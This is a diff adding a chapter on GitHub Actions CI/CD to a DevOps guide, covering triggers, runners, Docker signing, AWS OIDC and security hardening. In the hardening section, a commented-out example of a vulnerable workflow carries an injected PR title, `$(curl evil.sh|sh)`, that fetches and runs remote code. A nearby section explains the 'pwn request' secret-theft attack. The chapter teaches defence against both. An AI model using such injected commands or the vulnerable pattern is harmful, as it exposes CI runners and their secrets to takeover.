@@ -155,7 +155,7 @@ flowchart LR
 | **04** | Bash, Python & Infrastructure Automation | Robust scripting, APIs, JSON/YAML, backups, health checks | Automated server maintenance & backup toolkit (Bash + Python) | **Completed** |
 | **05** | Ansible & Configuration Management | Agentless SSH automation, roles, Jinja2, Vault, dynamic inventory, Molecule | Multi-node Linux fleet provisioning matching Phase 01–02 baseline | **Completed** |
 | **06** | Build Automation & Application Testing | Maven/Gradle, JUnit/TestNG, integration/API tests, SonarQube, SCA | Spring Boot 4.2 multi-module CI build & quality gate system | **Completed** |
-| **07** | GitHub Actions — Complete CI/CD Engineering | Deep dive: triggers, matrices, reusable workflows, Docker, OIDC/AWS, K8s, security, vs Jenkins | 8 CI/CD pipelines spanning Java, Python, Frontend, AI, Docker, AWS, K8s, Terraform | Pending |
+| **07** | GitHub Actions — Complete CI/CD Engineering | Deep dive: triggers, matrices, reusable workflows, Docker, OIDC/AWS, K8s, security, vs Jenkins | 8 CI/CD pipelines spanning Java, Python, Frontend, AI, Docker, AWS, K8s, Terraform | **Completed** |
 | **08** | Jenkins & Enterprise CI/CD Engineering | Controller/agents, declarative/scripted pipelines, shared libraries, K8s agents | Enterprise Jenkins pipeline for Spring Boot microservices | Pending |
 | **09** | Docker & Container Engineering | Layers, multi-stage, BuildKit, networking, volumes, Compose, scanning | Containerized Spring Boot + PostgreSQL + Redis + Kafka + Nginx stack | Pending |
 | **10** | Terraform & Infrastructure as Code | Modules, remote state/locking, workspaces, drift, testing, CI/CD | Reusable AWS Terraform module suite with remote state & policy checks | Pending |
@@ -259,8 +259,8 @@ Mastering Phase 01 converts infrastructure from a black box into a transparent, 
 
 # Table of Contents
 
-> **Edition:** 1.0-draft (In Progress — Phase 06 of 20)  
-> **Completed Phases:** 6 / 20  
+> **Edition:** 1.0-draft (In Progress — Phase 07 of 20)  
+> **Completed Phases:** 7 / 20  
 > **Last Updated:** 2026-12-23  
 > **Final Consolidated PDF Target:** `Modern_DevOps_Software_AI_Engineering_Complete_Guide.pdf` (NOT YET BUILT — pending Phase 20)
 
@@ -671,6 +671,38 @@ Mastering Phase 01 converts infrastructure from a black box into a transparent, 
   - [6.9 Practical Exercises (Section H)](#69-practical-exercises-section-h)
   - [6.10 Interview Preparation (Section I)](#610-interview-preparation-section-i)
 - [Phase 06 Summary, Checkpoints, and Handoff to Phase 07](#phase-06-summary-checkpoints-and-handoff-to-phase-07)
+- [Phase 07 — GitHub Actions: Complete CI/CD Engineering](#phase-07-github-actions-complete-cicd-engineering)
+  - [7.1 Subsection A — GitHub Actions Fundamentals](#71-subsection-a-github-actions-fundamentals)
+    - [A. Architecture & Execution Lifecycle](#a-architecture-execution-lifecycle)
+    - [B. Runners: GitHub-Hosted vs. Self-Hosted](#b-runners-github-hosted-vs-self-hosted)
+    - [C. Environment Variables, Contexts, Expressions, and Workflow Commands](#c-environment-variables-contexts-expressions-and-workflow-commands)
+- [Phase 07 (Part 2) — Subsection B: Workflow Triggers & Security Implications](#phase-07-part-2-subsection-b-workflow-triggers-security-implications)
+  - [7.2 Complete Trigger Matrix](#72-complete-trigger-matrix)
+    - [The "Pwn Request" Exploit (`pull_request_target` + Checkout)](#the-pwn-request-exploit-pull_request_target-checkout)
+    - [Branch, Path, Tag Filters & Conditionals](#branch-path-tag-filters-conditionals)
+- [Phase 07 (Part 3) — Subsection C: Advanced Workflow Engineering](#phase-07-part-3-subsection-c-advanced-workflow-engineering)
+  - [7.3 DAGs, Matrices, Dynamic Matrices, and Outputs](#73-dags-matrices-dynamic-matrices-and-outputs)
+  - [7.4 Reusable Workflows vs. Composite, JavaScript, and Docker Actions](#74-reusable-workflows-vs-composite-javascript-and-docker-actions)
+- [Phase 07 (Part 4) — Subsection D: CI for Java, Python/FastAPI, React/Angular, and AI/ML](#phase-07-part-4-subsection-d-ci-for-java-pythonfastapi-reactangular-and-aiml)
+  - [7.5 Four Stack-Specific CI Blueprints](#75-four-stack-specific-ci-blueprints)
+- [Phase 07 (Part 5) — Subsection E: GitHub Actions and Docker](#phase-07-part-5-subsection-e-github-actions-and-docker)
+  - [7.6 Container Supply-Chain Pipeline (Buildx → Scan → SBOM → Sign → Attest)](#76-container-supply-chain-pipeline-buildx-scan-sbom-sign-attest)
+- [Phase 07 (Part 6) — Subsections F & G: GitHub Actions with AWS and Kubernetes](#phase-07-part-6-subsections-f-g-github-actions-with-aws-and-kubernetes)
+  - [7.7 Subsection F — AWS OIDC Federation (Zero Long-Lived Keys!)](#77-subsection-f-aws-oidc-federation-zero-long-lived-keys)
+  - [7.8 Subsection G — GitHub Actions & Kubernetes / GitOps](#78-subsection-g-github-actions-kubernetes-gitops)
+- [Phase 07 (Part 7) — Subsection H: GitHub Actions Security Hardening](#phase-07-part-7-subsection-h-github-actions-security-hardening)
+  - [7.9 Enterprise Security Checklist (Every Control Explained)](#79-enterprise-security-checklist-every-control-explained)
+- [Phase 07 (Part 8) — Subsection I: GitHub Actions vs. Jenkins](#phase-07-part-8-subsection-i-github-actions-vs-jenkins)
+  - [7.10 Eleven-Dimension Enterprise Comparison](#710-eleven-dimension-enterprise-comparison)
+  - [When to Choose Which — Or Both Together!](#when-to-choose-which-or-both-together)
+- [Phase 07 (Part 9) — All 8 Practical Projects Guide (`projects/phase-07-github-actions/`)](#phase-07-part-9-all-8-practical-projects-guide-projectsphase-07-github-actions)
+  - [7.11 Portfolio Matrix (All 8 Required Projects)](#711-portfolio-matrix-all-8-required-projects)
+    - [Enterprise Promotion Flow (Project 08)](#enterprise-promotion-flow-project-08)
+    - [Verification & Testing Notes](#verification-testing-notes)
+- [Phase 07 (Part 10) — Practical Exercises and Interview Preparation](#phase-07-part-10-practical-exercises-and-interview-preparation)
+  - [7.12 Hands-On Exercises (Section H)](#712-hands-on-exercises-section-h)
+  - [7.13 Interview Preparation (Section I)](#713-interview-preparation-section-i)
+- [Phase 07 Summary, Checkpoints, and Handoff to Phase 08](#phase-07-summary-checkpoints-and-handoff-to-phase-08)
 - [Appendix A — Glossary of Terms](#appendix-a-glossary-of-terms)
 - [Appendix B — Official Documentation and References](#appendix-b-official-documentation-and-references)
   - [Phase 01 — Linux Administration & OS Fundamentals](#phase-01-linux-administration-os-fundamentals)
@@ -679,6 +711,7 @@ Mastering Phase 01 converts infrastructure from a black box into a transparent, 
   - [Phase 04 — Bash, Python & Infrastructure Automation](#phase-04-bash-python-infrastructure-automation)
   - [Phase 05 — Ansible & Configuration Management](#phase-05-ansible-configuration-management)
   - [Phase 06 — Build Automation & Application Testing](#phase-06-build-automation-application-testing)
+  - [Phase 07 — GitHub Actions CI/CD Engineering](#phase-07-github-actions-cicd-engineering)
 
 
 ---
@@ -5175,11 +5208,367 @@ Reply **`CONTINUE TO PHASE 07`** when ready.
 
 ---
 
+<!-- SOURCE: chapters/phase_07_github_actions/01_subsection_a_fundamentals.md -->
+
+# Phase 07 — GitHub Actions: Complete CI/CD Engineering
+
+> **Verified Phase 07 Baseline (December 2026 — Node.js 24 & ESM Era):**  
+> `actions/checkout@v7` | `actions/setup-java@v6` | `actions/setup-python@v7` | `actions/setup-node@v7` | `actions/cache@v6` | `actions/upload-artifact@v4+` | `github/codeql-action@v4` | `actions/attest-build-provenance@v4` (wraps `actions/attest`) | `docker/build-push-action@v6+` | `aws-actions/configure-aws-credentials@v4`  
+> **Self-Hosted Runner Minimum:** **`>= 2.327.1`** for Node.js 24 actions!  
+> **Companion Project Suite:** `projects/phase-07-github-actions/` (**8 executable CI/CD workflows + composite action + security validator**)
+
+---
+
+## 7.1 Subsection A — GitHub Actions Fundamentals
+
+### A. Architecture & Execution Lifecycle
+
+GitHub Actions is an **event-driven CI/CD orchestration engine** tightly integrated into GitHub repositories, rulesets, environments, and security scanning. Workflows live as YAML files under `.github/workflows/*.yml`.
+
+```mermaid
+flowchart LR
+    EVT["Event (push, pull_request, release, schedule, dispatch)"] --> CTL["GitHub Actions Control Plane"]
+    CTL --> J1["Job A (runs-on: ubuntu-latest — ephemeral VM)"]
+    CTL --> J2["Job B (parallel — needs: [])"]
+    J1 & J2 --> J3["Job C (needs: [A, B])"]
+    J3 --> ENV["GitHub Environment Gate (approval + scoped secrets + OIDC)"]
+    J1 -. "actions/upload-artifact / actions/cache@v6" .-> STG["Artifact & v2 Cache Storage"]
+    STG -.-> J3
+```
+
+**Core Hierarchy:** `Event` → `Workflow` (`.yml`) → `Job` (runs on one isolated **runner** VM, parallel by default!) → `Step` (shell `run:` or reusable `uses:` **Action**) → `Artifacts` / `Cache` / `Job Outputs`.
+
+### B. Runners: GitHub-Hosted vs. Self-Hosted
+
+| Dimension | **GitHub-Hosted Runners** | **Self-Hosted Runners (ARC / EC2)** |
+| :--- | :--- | :--- |
+| **Isolation** | **Fresh ephemeral VM per job**, destroyed after | Must be **ephemeral (`--ephemeral` / Kubernetes ARC!)** — persistent runners leak secrets between jobs! |
+| **VPC / GPU Access** | No private VPC or GPUs (except larger paid tiers) | **Direct private VPC/EKS & GPU access** for ML evals/internal deploys |
+| **Maintenance** | Zero (GitHub patches OS & runner) | You patch OS, Docker, runner **`>= 2.327.1`**, and egress |
+| **Public Repo Security** | Safe for external forks | **NEVER attach persistent self-hosted runners to public repos!** |
+
+### C. Environment Variables, Contexts, Expressions, and Workflow Commands
+
+- **Env precedence:** step `env:` > job `env:` > workflow `env:`.
+- **Key contexts:** `github.*` (`sha`, `ref`, `actor`, `event_name`), `env.*`, `vars.*` (non-secret repo/org vars), `secrets.*`, `needs.<job>.outputs.<key>`, `steps.<id>.outputs.<key>`, `matrix.*`, `runner.os`.
+- **Modern workflow commands (replace deprecated `::set-output`!):**
+  ```bash
+  echo "version=1.2.3" >> "$GITHUB_OUTPUT"
+  echo "APP_ENV=staging" >> "$GITHUB_ENV"
+  echo "### Build Summary" >> "$GITHUB_STEP_SUMMARY"
+  ```
+- **Artifacts vs. Cache:**
+  - **Cache (`actions/cache@v6`, v2 cache API):** speeds up *re-downloadable dependencies* (`~/.m2`, `uv`, `node_modules`) — cache misses must **never** break a build!
+  - **Artifacts (`actions/upload-artifact@v4+`, `v1–v3` deprecated):** passes **build outputs** (JARs, coverage XML, SBOMs, eval reports) between jobs or for audit retention (`retention-days: 14`).
+
+---
+
+<!-- SOURCE: chapters/phase_07_github_actions/02_subsection_b_triggers.md -->
+
+# Phase 07 (Part 2) — Subsection B: Workflow Triggers & Security Implications
+
+## 7.2 Complete Trigger Matrix
+
+| Trigger | Fires When | Classic Use | Security Risk |
+| :--- | :--- | :--- | :--- |
+| **`push`** | Commit pushed to matching branch/tag | Build, publish image on `main`/`v*` | Low–Medium (trusted write access) |
+| **`pull_request`** | PR opened/updated/reopened | CI tests, lint, plan (read-only token, **no secrets for forks!**) | Low (runs **merged PR commit** safely sandboxed) |
+| **`pull_request_target`** | PR event, running **base-branch workflow** | Label PRs, comment welcome message | **CRITICAL ("pwn request")** — holds **write token & secrets**! |
+| **`workflow_dispatch`** | Manual UI / API trigger with typed `inputs:` | Hotfix deploys, rollbacks, ad-hoc evals | Guard via Environment approvals |
+| **`schedule`** | Cron (UTC; **not exact-to-the-second!**) | Nightly CVE scans, ML drift checks, Dependabot | Can drop during heavy load |
+| **`release`** | GitHub Release published/prereleased | Publish packages, deploy prod tag | Verify Tag Ruleset protection! |
+| **`workflow_call`** | Called by another workflow (reusable!) | Enterprise shared CI templates | Pin callee ref/SHA |
+| **`workflow_run`** | After another workflow completes | Follow-up comment/deploy after untrusted PR CI | **High** if blindly extracting untrusted artifacts/code! |
+| **`repository_dispatch`** | External webhook/API event | Cross-repo GitOps promotion | Restrict token scope & validate payload |
+
+### The "Pwn Request" Exploit (`pull_request_target` + Checkout)
+
+```mermaid
+flowchart LR
+    ATK["External Fork PR (malicious pom.xml / build script)"] --> PRT["pull_request_target (BASE token = write + SECRETS exposed!)"]
+    PRT -- "UNSAFE checkout of head.sha (blocked by checkout@v7 default!)" --> RCE["Attacker code steals secrets / pushes to main!"]
+    PRT -- "SAFE: actions/checkout@v7 default (refuses fork PR code!)" --> OK["Safe metadata-only check OR isolated workflow"]
+```
+
+> **2026 Security Guarantee:** `actions/checkout@v7` **refuses by default** to check out untrusted fork PR code inside `pull_request_target` or `workflow_run` unless someone explicitly adds `allow-unsafe-pr-checkout: true`—never bypass it!
+
+### Branch, Path, Tag Filters & Conditionals
+
+```yaml
+on:
+  push:
+    branches: [main, "release/*"]
+    tags: ["v*"]
+    paths: ["services/orders/**", "pom.xml"]
+    paths-ignore: ["**/*.md", "docs/**"]
+```
+- **Tip:** Never pair `paths:` filters with a **required Ruleset status check**, or PRs touching only `README.md` sit stuck "Expected — Waiting for status to be reported"! Instead, add a tiny summary aggregator job that always runs (`if: always()`).
+- Use `if: github.event_name == 'push' && github.ref == 'refs/heads/main'` to skip publish/deploy steps on PRs.
+
+---
+
+<!-- SOURCE: chapters/phase_07_github_actions/03_subsection_c_advanced_engineering.md -->
+
+# Phase 07 (Part 3) — Subsection C: Advanced Workflow Engineering
+
+## 7.3 DAGs, Matrices, Dynamic Matrices, and Outputs
+
+- **Parallel by default; serialize via `needs:`:** Jobs run concurrently across independent runners. Use `outputs:` to pass small strings (`version`, `image_digest`, `changed_services`) downstream:
+  ```yaml
+  jobs:
+    detect:
+      runs-on: ubuntu-latest
+      outputs:
+        matrix: ${{ steps.set.outputs.matrix }}
+      steps:
+        - id: set
+          run: echo 'matrix=["order-service","catalog-service"]' >> "$GITHUB_OUTPUT"
+
+    build:
+      needs: detect
+      if: ${{ needs.detect.outputs.matrix != '[]' }}
+      strategy:
+        fail-fast: false        # Show ALL broken services, don't cancel siblings!
+        matrix:
+          service: ${{ fromJSON(needs.detect.outputs.matrix) }}
+      runs-on: ubuntu-latest
+      steps:
+        - run: echo "Building ${{ matrix.service }}"
+  ```
+- **Concurrency & Cancellation:**
+  ```yaml
+  concurrency:
+    group: ${{ github.workflow }}-${{ github.ref }}
+    cancel-in-progress: true    # TRUE for PR CI; FALSE for production deploys (never kill mid-terraform-apply!)
+  ```
+
+## 7.4 Reusable Workflows vs. Composite, JavaScript, and Docker Actions
+
+| Mechanism | Purpose | Supports Secrets / Multiple Jobs? | Runs On |
+| :--- | :--- | :--- | :--- |
+| **Reusable Workflow (`workflow_call`)** | Standardize full multi-job pipelines across 50 repos | **Yes** (multi-job, Environments, explicit `secrets:`) | Caller's runners |
+| **Composite Action (`action.yml`)** | Reuse a sequence of shell/action steps inside one job | Uses caller step env/inputs | Any OS |
+| **JavaScript Action (Node 24)** | Fast cross-platform API/logic actions | Yes (via inputs) | Linux/macOS/Windows |
+| **Docker Action (`Dockerfile`)** | Bundle arbitrary CLI tools cleanly | Yes (via inputs/env) | **Linux runners only** |
+
+**Rule of Thumb:** Start with a **composite action** for shared setup steps (`setup-java` + Maven cache + auth), graduate to **`workflow_call` reusable workflows** for org-wide build/scan/deploy contracts, and write **JS/Docker actions** only when reusable logic genuinely outgrows shell scripts.
+
+---
+
+<!-- SOURCE: chapters/phase_07_github_actions/04_subsection_d_stack_ci.md -->
+
+# Phase 07 (Part 4) — Subsection D: CI for Java, Python/FastAPI, React/Angular, and AI/ML
+
+## 7.5 Four Stack-Specific CI Blueprints
+
+| Stack | Runtime Setup Action | Key CI Stages | Critical Cache / Artifact |
+| :--- | :--- | :--- | :--- |
+| **Java & Spring Boot** | `actions/setup-java@v6` (`temurin`, `25`/`21`, `cache: maven`) | `./mvnw -B verify` (JUnit 6 / TestNG, Failsafe ITs, JaCoCo, SonarQube, JAR) | `~/.m2/repository`, JAR + JaCoCo XML |
+| **Python & FastAPI** | `actions/setup-python@v7` (`3.13`/`3.14`) + `uv` | `uv sync --frozen`, `ruff check`, `mypy`/`pyright`, `pytest --cov`, wheel build | `uv` cache, coverage XML, `.whl` |
+| **React & Angular** | `actions/setup-node@v7` (`22`/`24`, npm cache built-in; or `pnpm`) | `npm ci` / `pnpm install --frozen-lockfile`, lint, typecheck, unit tests, `build` | npm/pnpm store, `dist/` bundle |
+| **AI & Machine Learning** | `actions/setup-python@v7` + `uv` | Data schema validation, unit tests, **eval-set threshold gate**, MLflow tracking URI, model artifact hash | Model card + eval metrics JSON (`upload-artifact`) |
+
+> **Remember `setup-node@v7` Breaking Change:** Legacy `NODE_AUTH_TOKEN` implicit fallback was removed—pass registry tokens explicitly if publishing private npm packages!
+
+> **AI CI Cost & Determinism Rule:** Never run full GPU fine-tuning or expensive live LLM calls on every PR commit! Use **mocked/cached VCR fixtures** + **small golden evaluation slices** on PRs, and schedule heavy live eval/MLflow runs nightly (`schedule`) or on release tags (`release`).
+
+---
+
+<!-- SOURCE: chapters/phase_07_github_actions/05_subsection_e_docker.md -->
+
+# Phase 07 (Part 5) — Subsection E: GitHub Actions and Docker
+
+## 7.6 Container Supply-Chain Pipeline (Buildx → Scan → SBOM → Sign → Attest)
+
+```mermaid
+flowchart LR
+    SRC["Source + Dockerfile (multi-stage)"] --> BX["Buildx + BuildKit (type=gha cache, amd64/arm64)"]
+    BX --> TRV["Trivy Image Scan (CRITICAL/HIGH gate)"]
+    TRV --> SBOM["Syft / BuildKit SBOM (SPDX / CycloneDX)"]
+    SBOM --> PUSH["Push by Immutable Digest (GHCR / ECR / Docker Hub)"]
+    PUSH --> SIGN["Cosign Keyless Sign (OIDC) + actions/attest-build-provenance@v4"]
+```
+
+- **BuildKit + GHA Cache:** `cache-from: type=gha` and `cache-to: type=gha,mode=max` cuts rebuilds from 5 minutes to ~30 seconds!
+- **Tagging Strategy:** **Never deploy `:latest`!** Tag immutably with `sha-<short>` and SemVer `vX.Y.Z` (`docker/metadata-action`) and reference **by `@sha256:...` digest** in Kubernetes/Argo CD (Phases 12–13)!
+- **Multi-platform:** `platforms: linux/amd64,linux/arm64` supports AWS Graviton (`arm64` = ~20% cheaper compute!).
+- **Registry Auth:**
+  - **GHCR (`ghcr.io`):** uses `GITHUB_TOKEN` with `packages: write` (zero extra secrets!).
+  - **AWS ECR:** uses **OIDC** + `aws-actions/amazon-ecr-login` (zero static IAM keys!).
+  - **Docker Hub:** scoped PAT in secret (avoid account-wide password).
+- **Signing & SBOM:** Generate SPDX/CycloneDX SBOM (`provenance: true, sbom: true` in `docker/build-push-action`), sign keyless via **Sigstore Cosign** (Fulcio/Rekor using GitHub OIDC!), and attach SLSA provenance via **`actions/attest-build-provenance@v4`** (wrapping `actions/attest`!).
+
+---
+
+<!-- SOURCE: chapters/phase_07_github_actions/06_subsection_f_g_aws_k8s.md -->
+
+# Phase 07 (Part 6) — Subsections F & G: GitHub Actions with AWS and Kubernetes
+
+## 7.7 Subsection F — AWS OIDC Federation (Zero Long-Lived Keys!)
+
+**Never store `AWS_ACCESS_KEY_ID` + `AWS_SECRET_ACCESS_KEY` in GitHub Secrets!** Static keys leak, never expire, and have broad blast radius. Instead, configure **OpenID Connect (OIDC)** between GitHub and AWS IAM:
+
+```mermaid
+sequenceDiagram
+    participant GHA as "GitHub Actions Runner"
+    participant OIDC as "GitHub OIDC Provider"
+    participant STS as "AWS STS (AssumeRoleWithWebIdentity)"
+    participant AWS as "AWS (ECR / S3 / ECS / EKS / Terraform)"
+
+    GHA->>OIDC: Request signed JWT (permissions: id-token: write)
+    OIDC-->>GHA: Short-lived JWT (sub=repo:org/repo:environment:prod)
+    GHA->>STS: Exchange JWT for temporary STS creds (15-60m TTL)
+    STS->>STS: Verify IAM Trust Policy matches exact repo + branch/env!
+    STS-->>GHA: Temp AccessKeyId + SecretAccessKey + SessionToken
+    GHA->>AWS: Deploy ECR / S3 / ECS / EKS / Terraform
+```
+
+**Critical IAM Trust Policy Condition:** Always restrict `token.actions.githubusercontent.com:sub` to the exact repo **and** branch/environment (e.g., `repo:rohitlavate97/devops-guide:environment:prod`), **never** `repo:org/*`!
+
+**AWS Target Integration Patterns:**
+- **S3 / CloudFront (React/Angular):** `aws s3 sync dist/ s3://... --delete` + CloudFront invalidation.
+- **EC2:** SSM Send-Command (`aws ssm send-command`) — zero inbound SSH port 22!
+- **ECR + ECS:** Build/push image → render task definition with immutable digest → `aws ecs update-service --force-new-deployment` + `wait services-stable`.
+- **EKS:** `aws eks update-kubeconfig --name <cluster>` → `helm upgrade --install --atomic` (details in Phase 12).
+- **Terraform:** `plan` on PR (comment diff, read-only role!), `apply` on `main` (write role scoped via GitHub Environment approval!).
+
+## 7.8 Subsection G — GitHub Actions & Kubernetes / GitOps
+
+- **Auth:** Short-lived OIDC tokens (`aws eks update-kubeconfig` or kubeconfig **never** committed!).
+- **Validate BEFORE deploy:** `helm lint`, `helm template | kubeconform -strict`, `kubectl apply --dry-run=server`.
+- **Rollout safety:** `helm upgrade --install --atomic --timeout 5m` or `kubectl rollout status deployment/order-service --timeout=180s` (auto-rollback on failed readiness probes!).
+- **Modern Best Practice (Push vs. Pull GitOps — Phase 13):** Instead of giving CI direct cluster-admin write access to prod EKS, have GitHub Actions **commit the new image digest into a GitOps manifest repo** and let **Argo CD** reconcile inside the cluster!
+
+---
+
+<!-- SOURCE: chapters/phase_07_github_actions/07_subsection_h_security.md -->
+
+# Phase 07 (Part 7) — Subsection H: GitHub Actions Security Hardening
+
+## 7.9 Enterprise Security Checklist (Every Control Explained)
+
+1. **Least-Privilege `GITHUB_TOKEN`:** Set workflow-level `permissions: {}` or `permissions: contents: read`, and elevate *only* on the specific job needing `packages: write`, `id-token: write`, or `security-events: write`.
+2. **Three Secret Tiers:** **Repository** (lowest scope) < **Organization** (shared allow-listed repos) < **Environment** (`prod` secrets released *only* after manual reviewer approval + branch restriction!). Prefer **OIDC** over static cloud keys!
+3. **Secret Masking Pitfall:** GitHub masks exact secret strings—**it does NOT mask base64/JSON-escaped transforms** (`echo "$SECRET" | base64` prints plaintext!). Never echo secrets.
+4. **Script Injection Prevention (CRITICAL!):** **NEVER** interpolate untrusted `${{ github.event.pull_request.title }}`, branch names, or commit messages directly inside `run:`:
+   ```yaml
+   # VULNERABLE — attacker PR title `$(curl evil.sh|sh)` executes!
+   # run: echo "${{ github.event.pull_request.title }}"
+
+   # SAFE — pass through environment variable!
+   env:
+     PR_TITLE: ${{ github.event.pull_request.title }}
+   run: printf '%s\n' "$PR_TITLE"
+   ```
+5. **SHA-Pin Third-Party Actions:** Mutable tags (`@v4`, `@main`) can be hijacked (as seen in real-world supply-chain compromises!). Pin external actions to their **40-char commit SHA** with a version comment (`uses: third-party/action@<40-hex-sha> # v4.1.0`) and let **Dependabot** update SHAs weekly!
+6. **CodeQL (`github/codeql-action@v4`, Node 24):** Automated semantic SAST scanning on PRs & weekly schedule.
+7. **Dependabot & Dependency Review (`actions/dependency-review-action`):** Fail PRs introducing new `HIGH`/`CRITICAL` CVEs or banned copyleft licenses before merge!
+8. **Artifact Attestations (`actions/attest-build-provenance@v4` / `actions/attest`):** Cryptographically prove a binary/container came from *this* repo, commit, and workflow—verifiable at runtime/admission (Phase 15!).
+9. **Hardened Self-Hosted Runners:** Ephemeral VMs/Kubernetes ARC pods, private repos only, restricted egress firewall, non-root execution, runner version `>= 2.327.1`, separate runner pools for untrusted PRs vs. prod deploys!
+
+---
+
+<!-- SOURCE: chapters/phase_07_github_actions/08_subsection_i_gha_vs_jenkins.md -->
+
+# Phase 07 (Part 8) — Subsection I: GitHub Actions vs. Jenkins
+
+## 7.10 Eleven-Dimension Enterprise Comparison
+
+| Dimension | **GitHub Actions** | **Jenkins (Phase 08)** |
+| :--- | :--- | :--- |
+| **Architecture** | Managed SaaS event-driven control plane + ephemeral runners | Self-hosted Java controller + distributed agents |
+| **Runner / Agent Mgmt** | Zero ops (hosted); K8s ARC for self-hosted | You patch/upgrade controller, Java, plugins, agents, HA |
+| **Scalability** | Elastic burst horizontally in seconds | Scales well with K8s/EC2 agent plugins; controller can bottleneck |
+| **Security Model** | Native OIDC, Environments, Rulesets, Push Protection, `GITHUB_TOKEN` | Requires careful RBAC, Vault/Creds plugin, agent isolation, plugin CVE patching |
+| **Reusability** | Marketplace Actions + `workflow_call` + Composite Actions | 1,800+ plugins + Groovy Shared Libraries (powerful, fragile upgrades!) |
+| **Maintenance Burden** | **Very low** | **High** (plugin dependency hell!) |
+| **Cost Model** | Free tier + per-minute billing (private repos; watch heavy monorepos!) | Compute-only infra cost + **engineer ops labor** (often dominates!) |
+| **Enterprise Adoption** | Default for new cloud-native/GitHub teams | Deeply entrenched in banks, legacy on-prem, air-gapped fleets |
+| **Cloud Integration** | First-class OIDC to AWS/Azure/GCP | Good via plugins / IAM instance roles |
+| **Kubernetes Integration** | Excellent (`helm`, Argo CD, ARC runners) | Strong (Jenkins Kubernetes plugin ephemeral pod agents) |
+| **Best Use Cases** | GitHub-hosted code, OSS, SaaS, fast OIDC/Docker/K8s CI/CD | Complex custom Groovy pipelines, non-GitHub VCS, air-gapped on-prem, legacy enterprise migrations |
+
+## When to Choose Which — Or Both Together!
+
+- **Choose GitHub Actions** when your source lives on GitHub and you want minimal platform maintenance, native PR/Ruleset/CodeQL/OIDC integration, and modern reusable YAML.
+- **Choose Jenkins** when compliance mandates fully air-gapped self-hosted orchestration, non-GitHub VCS (Bitbucket Server/Perforce), or massive existing Groovy Shared Library investments.
+- **Hybrid ("Both Together"):** Common in enterprises migrating gradually—keep **GitHub Actions** for fast PR CI, linting, CodeQL, Docker builds, and security gates, while triggering legacy **Jenkins** jobs via webhook/API strictly for mainframe/on-prem release steps until retired!
+
+---
+
+<!-- SOURCE: chapters/phase_07_github_actions/09_projects_01_to_08_guide.md -->
+
+# Phase 07 (Part 9) — All 8 Practical Projects Guide (`projects/phase-07-github-actions/`)
+
+## 7.11 Portfolio Matrix (All 8 Required Projects)
+
+| # | Workflow File | Stack / Capability | Security & Reliability Highlights |
+| :---: | :--- | :--- | :--- |
+| **1** | `workflows/01-java-spring-ci.yml` | Maven 3.9, JDK 21, `setup-java@v6`, JaCoCo artifact, **CodeQL `v4`** | Separate `security-events: write` only on `codeql` job; `cancel-in-progress: true` |
+| **2** | `workflows/02-fullstack-ci.yml` | Parallel **Java 25** + **Python 3.13** + **Node 24** (`setup-node@v7`) | `gate-summary` (`if: always()`) avoids stuck path-filtered Ruleset checks! |
+| **3** | `workflows/03-docker-publish-sign.yml` | Buildx + BuildKit GHA cache + multi-arch `amd64`/`arm64` + GHCR + SBOM | Immutable `sha-`/SemVer tags, **`actions/attest-build-provenance@v4`**, `cancel-in-progress: false` |
+| **4** | `workflows/04-aws-oidc-deploy.yml` | AWS **OIDC** (`configure-aws-credentials@v4`) → ECS rolling wait | Zero static IAM keys! Scoped via GitHub Environment (`staging`/`prod`) |
+| **5** | `workflows/05-k8s-helm-deploy.yml` | EKS kubeconfig via OIDC → `helm lint` → `helm upgrade --atomic` | Auto-rollback on failed probes; immutable `sha256` digest input |
+| **6** | `workflows/06-terraform-cicd.yml` | `fmt`/`init`/`validate` PR check → `apply` on `main` | `production` Environment approval gate; `cancel-in-progress: false` |
+| **7** | `workflows/07-ai-ml-ci.yml` | `setup-python@v7` + `cache@v6` (`uv`) + data/eval threshold + MLflow hook | Nightly `schedule` + path-filtered PR eval slice (controls GPU/API cost!) |
+| **8** | `workflows/08-enterprise-multi-env.yml` | `release: published` → `dev` → `staging` → `production` | Uses reusable Composite Action; **zero rebuild** between environments! |
+
+### Enterprise Promotion Flow (Project 08)
+
+```mermaid
+flowchart LR
+    REL["Signed Release Tag vX.Y.Z"] --> DEV["deploy-dev (composite action)"]
+    DEV --> STG["deploy-staging (smoke & contract tests)"]
+    STG --> GATE["Environment Approval Gate (production + branch rule)"]
+    GATE --> PROD["deploy-prod (exact same immutable digest!)"]
+```
+
+### Verification & Testing Notes
+- Static linter (`scripts/validate_workflows.py`) checks least-privilege `permissions:`, `concurrency:`, zero `::set-output`, zero static `AWS_SECRET_ACCESS_KEY`, `actions/checkout@v7`+, `pull_request_target` fork safety, and **blocks `${{ github.event.* }}` script injection inside `run:`**!
+- Live execution of Docker/AWS/EKS/Terraform/CodeQL workflows requires a GitHub repository, OIDC IAM roles, and target clusters (built in **Phases 09–13**). Always replace `@vX` tags with 40-char commit SHAs in regulated production repos!
+
+---
+
+<!-- SOURCE: chapters/phase_07_github_actions/10_exercises_and_interviews.md -->
+
+# Phase 07 (Part 10) — Practical Exercises and Interview Preparation
+
+## 7.12 Hands-On Exercises (Section H)
+- **Beginner:** (1) Write a 2-job workflow passing a version string via `$GITHUB_OUTPUT` + `needs.<job>.outputs`; (2) compare `actions/cache@v6` vs `actions/upload-artifact@v4`; (3) add a Markdown table to `$GITHUB_STEP_SUMMARY`; (4) fix a deprecated `::set-output` snippet.
+- **Intermediate:** (5) Convert Project 01 into a **reusable workflow (`workflow_call`)** called by two repos; (6) build a **dynamic matrix** detecting only changed services in `services/*`; (7) configure `concurrency:` safely (`cancel-in-progress: true` for PR vs `false` for Terraform apply); (8) add a negative test in `validate_workflows.py` catching `pull_request_target` + `allow-unsafe-pr-checkout: true`.
+- **Advanced:** (9) Wire real **GitHub OIDC → AWS IAM Role** restricting `sub` to `repo:org/repo:environment:prod` and confirm `aws sts get-caller-identity` with zero static keys; (10) publish a multi-arch `amd64/arm64` image to GHCR with **SBOM + `actions/attest-build-provenance@v4`** and verify via `gh attestation verify`; (11) run **actionlint** + Dependabot SHA pinning; (12) architect an ephemeral **ARC (Actions Runner Controller)** self-hosted runner pool inside Kubernetes with isolated egress!
+
+## 7.13 Interview Preparation (Section I)
+1. **Why is `pull_request_target` dangerous?** Runs base-branch workflow with **write `GITHUB_TOKEN` + repo secrets** even for external fork PRs. Checking out untrusted fork code enables immediate RCE & secret theft (**"pwn request"**). `actions/checkout@v7` blocks that by default!
+2. **How do you stop script injection in `run:` steps?** Never interpolate `${{ github.event.pull_request.title }}` directly inside `run:`—bind it to an `env:` variable and quote `"$PR_TITLE"` in shell.
